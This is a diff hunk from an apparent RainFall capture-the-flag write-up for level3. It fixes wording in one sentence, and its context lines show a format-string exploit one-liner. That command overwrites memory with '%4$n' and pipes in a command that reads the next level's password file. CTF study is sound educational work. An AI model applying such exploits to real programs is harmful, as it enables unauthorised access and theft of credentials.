@@ -100,7 +100,7 @@ b209ea91ad69ef36f2cf0fcbbc24c739fd10464cf545b20bea8572ebdc3c36fa
 > 64/4=16
 > Offset between 4 and 19 could be used to write 64 bytes.
 
-Exploit and log to next level.
+Exploit and log on to the next level.
 
 ```gdb
 level3@RainFall:~$ (python -c "print '\x8c\x98\x04\x08'*16 + '%4\$n'"; echo "cat /home/user/level4/.pass") | ./level3
